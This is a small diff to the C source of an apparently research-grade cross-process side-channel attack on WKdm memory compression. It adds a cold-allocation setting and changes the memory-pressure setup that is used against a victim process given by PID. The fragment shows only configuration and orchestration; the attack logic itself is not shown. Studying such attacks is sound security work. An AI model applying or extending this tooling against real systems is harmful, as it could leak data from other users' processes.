@@ -1,4 +1,4 @@
-/* attacker.c — Main orchestration for cross-process WKdm attack. */
+/* attacker.c - Main orchestration for cross-process WKdm attack. */
 
 #include "attack.h"
 
@@ -13,6 +13,7 @@ int main(int argc, char** argv) {
   int pressure_margin_mb = ENV_INT("WKDM_PRESSURE_MARGIN_MB", ATTACK_PRESSURE_MARGIN_MB);
   int pressure_window_pct = ENV_INT("WKDM_CHURN_WINDOW_PCT", ATTACK_CHURN_WINDOW_PCT);
   int pressure_workers = ENV_INT("WKDM_CHURN_WORKERS", ATTACK_CHURN_WORKERS);
+  int cold_alloc_mb = ENV_INT("WKDM_COLD_ALLOC_MB", ATTACK_COLD_ALLOC_MB);
 
   if (argc != 2 && argc != 4) {
     LOG_ERROR("Usage: %s <victim_pid> [scan_lo_upper22 scan_hi_upper22]\n", argv[0]);
@@ -54,14 +55,14 @@ int main(int argc, char** argv) {
 
   const int pressure_core_tag_base = ATTACK_CHURN_CORE_TAG_BASE;
 
-  LOG_INFO("Pressure setup: margin=%dMB window=%d%% workers=%d churn-core-tags=%d..%d\n",
-               pressure_margin_mb, pressure_window_pct, pressure_workers, pressure_core_tag_base,
+  LOG_INFO("Pressure setup: margin=%dMB window=%d%% workers=%d cold=%dMB churn-core-tags=%d..%d\n",
+               pressure_margin_mb, pressure_window_pct, pressure_workers, cold_alloc_mb, pressure_core_tag_base,
                pressure_core_tag_base + pressure_workers - 1);
 
   uint64_t pressure_start = now_ns();
   uint64_t phys = get_phys_mem();
-  if (setup_pressure(&pressure, phys, pressure_margin_mb, pressure_window_pct, pressure_workers,
-                     pressure_core_tag_base) < 0) {
+  if (setup_pressure_compression(&pressure, phys, pressure_margin_mb, pressure_window_pct, pressure_workers,
+                                 pressure_core_tag_base, cold_alloc_mb) < 0) {
     LOG_ERROR("FATAL: pressure setup failed\n");
     return 1;
   }
